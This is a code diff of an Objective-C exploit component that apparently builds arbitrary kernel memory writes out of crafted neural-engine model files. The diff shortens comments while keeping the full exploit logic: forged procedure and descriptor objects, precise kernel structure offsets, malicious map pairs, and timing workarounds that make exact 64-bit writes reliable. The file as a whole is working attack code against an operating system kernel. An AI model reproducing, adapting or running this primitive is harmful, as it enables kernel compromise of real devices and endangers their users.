@@ -3,10 +3,8 @@
 #import <string.h>
 #import <unistd.h>
 
-// The zero carrier clears one aligned 8-byte kernel word. A two-map carrier
-// then restores its saved parser register through a small scratch procedure
-// before the model exits. Every offset below is a byte offset in the verified
-// HWX template or the target-owned 0x3000-byte kernel scratch range.
+// These byte offsets describe the verified HWX templates and the target-owned
+// 12 KiB scratch range used by zero and exact writes.
 static const uint64_t kZeroRedirectProcedureOffset = 0x2500ULL;
 static const uint64_t kZeroRedirectVectorOffset = 0x2620ULL;
 static const uint64_t kZeroRedirectDescriptorOffset = 0x2640ULL;
@@ -99,12 +97,8 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
         uint64_t value;
     } ZeroRedirectWrite;
     const ZeroRedirectWrite writes[] = {
-        // populateAllIOBinds first snapshots and sorts the bind range at
-        // +0xd0/+0xd8/+0xe0.  The redirected object lives in persistent
-        // scratch rather than a freshly zeroed allocation, so publish an
-        // explicit empty range before the driver sees it.  Without this,
-        // 24A94425 followed a stale entry equal to `procedure`, then faulted
-        // at descriptor->name (+0x68).
+        // Publish an empty bind range because this object persists in scratch.
+        // A stale entry can otherwise reach descriptor->name at byte 0x68.
         {procedure + 0xd0, vector},
         {procedure + 0xd8, vector},
         {procedure + 0xe0, vector},
@@ -112,8 +106,7 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
         {procedure + 0x108, vector + sizeof(uint64_t)},
         {procedure + 0x110, vector + sizeof(uint64_t)},
         {vector, descriptor},
-        // descriptor+0x32 is the 16-bit resource kind.  Type 10 maps to
-        // helper selector zero, which returns without storing through x4.
+        // Resource kind 10 returns without storing through x4.
         {descriptor + 0x30, 10ULL << 16},
     };
     BOOL prepared = YES;
@@ -161,10 +154,7 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
     }
     KRWModelLoadResult* result = [_transport loadModelData:model operation:KRWModelOperationZero error:error];
     if (!result) return [self fail:@"zero64 transport failure" code:25 error:error];
-    // The native H12 runtime graph is structurally complete, so the parser
-    // returns a live program after processing the malicious PlanarMap pair.
-    // Pin that completion shape as tightly as the legacy post-store reject:
-    // the exact H12 carrier has eight inputs and one output.
+    // Completed native graphs must match their confirmed input/output shape.
     BOOL h12Completed = _target.hwxCPUSubtype == 3 && _target.zeroMapCount == 1 && !result.exceptionRaised && result.loaded && result.programHandle != 0 && result.numInputs == 8 &&
                         result.numOutputs == 1 && !result.loadError;
     const BOOL s6Completed = _target.hwxCPUSubtype == 6 && _target.zeroMapCount == 1 && !result.exceptionRaised && result.loaded && result.programHandle != 0 && result.numInputs == 10 &&
@@ -275,26 +265,17 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
     } while (0)
     EXACT_SCRATCH_WRITE(context + 0xa0, stateVector);
     EXACT_SCRATCH_WRITE(context + 0xa8, stateVector + kExactStateCount * sizeof(uint64_t));
-    // traverseAllProcedureAndOperationGraphs appends one owned state pointer
-    // at the current end before it invokes either bind parser.  Reserve slot
-    // 9 for that append while slots 0..8 retain private parser caches.
+    // Slots 0 through 8 hold parser caches. Slot 9 receives one owned state.
     EXACT_SCRATCH_WRITE(context + 0xb0, stateVector + (kExactStateCount + 1) * sizeof(uint64_t));
-    // populateBindIO validates plane-name spans against this client-program
-    // window before it formats an error.  Keep the forged packed name/kind
-    // value (0x20000) inside a small, non-wrapping interval.
+    // Keep the packed plane name and kind inside a non-wrapping interval.
     EXACT_SCRATCH_WRITE(context + 0x18, 0);
     EXACT_SCRATCH_WRITE(context + 0xd8, 1);
-    // The caller reuses one cache per procedure across multiple variants, while
-    // rebuilding the input/output record vectors for every variant.  If the first
-    // variant publishes its current append index, a later nine-record builder can
-    // inherit index 9 and hit the strict index < count guard.  Pre-publish index 0
-    // for all three cached indices instead: every fresh builder owns record 0, and
-    // the caller can safely reuse that stable selection across variants.
+    // Every rebuilt record vector starts at index 0. Reusing index 9 would fail
+    // the later nine-record builder's strict index bound.
     for (NSUInteger i = 0; i < kExactStateCount; ++i) {
         const uint64_t laneState = state + i * kExactStateStride;
         EXACT_SCRATCH_WRITE(stateVector + i * sizeof(uint64_t), laneState);
-        // byte +0 is the published/valid bit; cached input indices at +4/+8
-        // and the cached output index at +0xc remain zero.
+        // Byte 0 is valid; the three cached indices remain zero.
         EXACT_SCRATCH_WRITE(laneState, 1);
         EXACT_SCRATCH_WRITE(laneState + 8, 0);
     }
@@ -303,20 +284,16 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
     EXACT_SCRATCH_WRITE(procedure + 0x40, logVector);
     EXACT_SCRATCH_WRITE(procedure + 0x50, triples);
     EXACT_SCRATCH_WRITE(procedure + 0x58, triples + 0x18);
-    // Keep the parser dormant while this graph is assembled.  The exact-write
-    // controls publish the single live bind only after every pointer is ready.
+    // Publish the live bind only after the complete graph is ready.
     EXACT_SCRATCH_WRITE(procedure + 0xa0, 0);
     EXACT_SCRATCH_WRITE(procedure + 0xa8, 0);
     EXACT_SCRATCH_WRITE(procedure + 0xb0, 0);
     EXACT_SCRATCH_WRITE(procedure + 0xb8, 0);
     EXACT_SCRATCH_WRITE(procedure + 0xc0, 0);
-    // The caller iterates [procedure+0x100,+0x108) and writes through the
-    // matching one-slot +0x118 range.  Keep this vector at exactly one entry;
-    // the larger parser-driven span is installed independently at +0x160.
+    // This one-entry vector writes through the range at procedure+0x118.
     EXACT_SCRATCH_WRITE(procedure + 0x100, descriptorVector);
     EXACT_SCRATCH_WRITE(procedure + 0x108, descriptorVector + 8);
-    // The exact-write controls replace +0x118/+0x120 with the requested output
-    // interval before the fake procedure is ever consumed.
+    // Controls replace +0x118/+0x120 with the requested output interval.
     EXACT_SCRATCH_WRITE(procedure + 0x130, metadataVector);
     EXACT_SCRATCH_WRITE(procedure + 0x138, metadataVector + 8);
     EXACT_SCRATCH_WRITE(procedure + 0x148, 0);
@@ -324,29 +301,23 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
     EXACT_SCRATCH_WRITE(procedure + 0x1f0, 0);
 
     EXACT_SCRATCH_WRITE(descriptorVector, descriptor);
-    // descriptor+0x32 is the 16-bit kind.  Kind 2 maps to helper type 9.
+    // Resource kind 2 selects helper type 9.
     EXACT_SCRATCH_WRITE(descriptor + 0x30, 2ULL << 16);
     EXACT_SCRATCH_WRITE(descriptor + 0x38, 0);
     EXACT_SCRATCH_WRITE(descriptor + 0x48, 0);
     EXACT_SCRATCH_WRITE(descriptor + 0x60, 0);
-    // The second exact-write control initializes descriptor+0x70 to the value.
     EXACT_SCRATCH_WRITE(metadataVector, metadata);
-    // Preserve the original exact-output metadata type. The two-map carrier's
-    // type-10 bind sentinel lives in an independent descriptor/metadata pair.
+    // The type-10 sentinel uses a separate descriptor and metadata pair.
     EXACT_SCRATCH_WRITE(metadata + 0x08, 0);
     EXACT_SCRATCH_WRITE(metadata + 0x48, 0);
     EXACT_SCRATCH_WRITE(metadata + 0x50, 0);
     EXACT_SCRATCH_WRITE(triples, 0);
     EXACT_SCRATCH_WRITE(triples + 8, 0);
     EXACT_SCRATCH_WRITE(triples + 0x10, 0);
-    // d395a8 treats +0x08/+0x10/+0x18 as begin/current/end.  Point begin at
-    // the post-record cursor: after the single observed append, current equals
-    // begin and d39d10 takes its empty-vector fast path.
+    // begin/current/end at +0x08/+0x10/+0x18 select the empty-vector path.
     EXACT_SCRATCH_WRITE(logVector + 0x08, logBufferEnd);
-    // The final exact-write control initializes current (+0x10) to logBuffer.
     EXACT_SCRATCH_WRITE(logVector + 0x18, logBufferEnd);
-    // The vector is followed by an unordered-map header.  These fields must
-    // not inherit scratch contents even though the empty fast path skips use.
+    // Clear the unordered-map header that follows the vector.
     EXACT_SCRATCH_WRITE(logVector + 0x20, 0);
     EXACT_SCRATCH_WRITE(logVector + 0x28, 0);
     EXACT_SCRATCH_WRITE(logVector + 0x30, 0);
@@ -365,10 +336,8 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
     EXACT_SCRATCH_WRITE(bindDescriptor + 0x38, 0);
     EXACT_SCRATCH_WRITE(bindDescriptor + 0x48, bindMetadata);
     EXACT_SCRATCH_WRITE(bindDescriptor + 0x60, 0);
-    // The exact-write controls mirror the value at +0x70 before launch.
     EXACT_SCRATCH_WRITE(bindDescriptor + 0x70, 0);
-    // Type 10 takes the bounded skip route. Type 9 enters a distinct helper
-    // and must remain exclusive to the exact-output descriptor.
+    // Type 10 skips the bind. Type 9 remains exclusive to exact output.
     EXACT_SCRATCH_WRITE(bindMetadata + 0x08, 10);
     EXACT_SCRATCH_WRITE(bindMetadata + 0x48, 0);
     EXACT_SCRATCH_WRITE(bindMetadata + 0x50, 0);
@@ -387,17 +356,11 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
                   KRWExactBindSentinelVectorOffset + kExactBindVectorCapacity * sizeof(uint64_t) <= kExactBindSentinelDescriptorOffset &&
                   kExactBindSentinelDescriptorOffset + 0x78 <= kExactBindSentinelMetadataOffset && kExactBindSentinelMetadataOffset + 0x58 <= kExactFakeProcedureOffset,
               @"exact descriptor/graph packing is outside protected scratch");
-    // Keep trace traffic bounded even when scratch is now outside the ring.
-    // H12's linker-padding scratch does not overlap that trace and its native
-    // zero graph is transient, so do not touch the unrelated counter here.
+    // H12 scratch does not overlap the trace, so leave its counter unchanged.
     if (!h12NaturalZero && ![self zero64AtAddress:traceCounter error:error]) return NO;
     for (NSUInteger i = 0; i < count; ++i) {
-        // The exact H12 scratch is loader-zeroed anonymous padding. Preserve
-        // every required zero instead of invoking the successful native zero
-        // graph, which later republishes parser residue. Values 1 and 10 are
-        // below that residue, so seed them with the monotonic carrier directly
-        // from loader zero; pointer-sized and larger fields remain safe under
-        // the normal zero+max composition.
+        // H12 scratch starts at zero. Seed scalars 1 and 10 with the monotonic
+        // carrier; use zero+max composition for larger values.
         BOOL fieldWritten = YES;
         if (!h12NaturalZero || writes[i].value != 0) {
             BOOL smallH12Scalar = h12NaturalZero && (writes[i].value == 1 || writes[i].value == 10);
@@ -419,14 +382,11 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
     }
     const BOOL h12DirectZero = UsesH12Carrier(&_target) && value == 0;
     if (UsesComposedExactWrite(&_target) && !h12DirectZero) {
-        // Clear the target first so the unsigned-max carrier produces the
-        // requested value exactly. UINT64_MAX needs no destructive clear.
+        // Zero then max writes an exact value; UINT64_MAX needs no clear.
         const BOOL transientTargetZero = value != UINT64_MAX;
         BOOL issued = transientTargetZero ? [self composedWrite64AtAddress:address value:value error:error] : [self write64MaxAtAddress:address value:value error:error];
         if (!issued) return NO;
-        // A two-map load can return before the final mapped store is visible.
-        // Its bounded completion window does not apply to the synchronous
-        // H12 post-store reject.
+        // Two-map loads need their measured 1.2 second visibility window.
         if (_target.zeroMapCount == 2) {
             usleep(1200 * 1000);
         }
@@ -434,9 +394,7 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
     }
     if (!_exactScratchReady && ![self prepareExactWriteScratchWithError:error]) return NO;
 
-    // The interval check in the type-9 helper uses [value, value+1).  The
-    // sole wrapping value cannot satisfy that comparison, but the old max
-    // primitive writes UINT64_MAX exactly without a destructive zero.
+    // [UINT64_MAX, UINT64_MAX+1) wraps, so use the max carrier directly.
     if (value == UINT64_MAX) {
         if (![self write64MaxAtAddress:address value:value error:error]) return NO;
         return YES;
@@ -470,13 +428,11 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
         EXACT_CONTROL(descriptor + 0x70, value);
         EXACT_CONTROL(bindDescriptor + 0x70, value);
     }
-    // ca9afc treats +0x118/+0x120 as a contiguous output range and
-    // ca9b14 stores directly at begin[index], not through an element.
+    // +0x118/+0x120 is the complete output byte range.
     EXACT_CONTROL(procedure + 0x118, address);
     EXACT_CONTROL(procedure + 0x120, targetEnd);
     EXACT_CONTROL(logVector + 0x10, logBuffer);
-    // This must be the final composed control: output parsing loops while
-    // procedure+0xa0 exceeds its next descriptor index.
+    // Publish the live descriptor count last.
     EXACT_CONTROL(procedure + 0xa0, 1);
 #undef EXACT_CONTROL
     NSCAssert(controlCount <= sizeof(controls) / sizeof(controls[0]), @"exact control write table overflow");
@@ -489,12 +445,7 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
             return NO;
         }
     }
-    // A two-map carrier can report completion before its final stores are
-    // necessarily visible.  On a repeated exact invocation, procedure+0x40's
-    // vector current still contained the prior post-append cursor when the
-    // carrier started, so d395a8 treated it as full and attempted to free the
-    // forged end pointer.  Let every control store, especially logVector+0x10,
-    // become visible before consuming the graph.
+    // Wait for every two-map control store before consuming the graph again.
     if (_target.zeroMapCount == 2) {
         usleep(1200 * 1000);
     }
@@ -504,10 +455,7 @@ static BOOL UsesH12Carrier(const KRWTarget* target) {
         return [self fail:@"write64_exact template scalar mismatch" code:29 error:error];
     }
     NSMutableData* model = [_exactWriteTemplate mutableCopy];
-    // The one-map graph reloads the caller procedure from main-sp+0xe0. The
-    // common two-map graph uses main-sp+0xd8. Each output plane advances four
-    // bytes, so the latter overwrite moves back two planes. The target plan
-    // records the low plane because the legacy subtype-5 graph is different.
+    // The profile records the caller-procedure plane for its graph variant.
     const uint32_t callerProcedureLowPlane = _target.exactCallerProcedureLowPlane;
     const uint32_t callerProcedureHighPlane = callerProcedureLowPlane + 1;
     const NSUInteger* maps = _exactWriteLayout.mapFileOffsets;
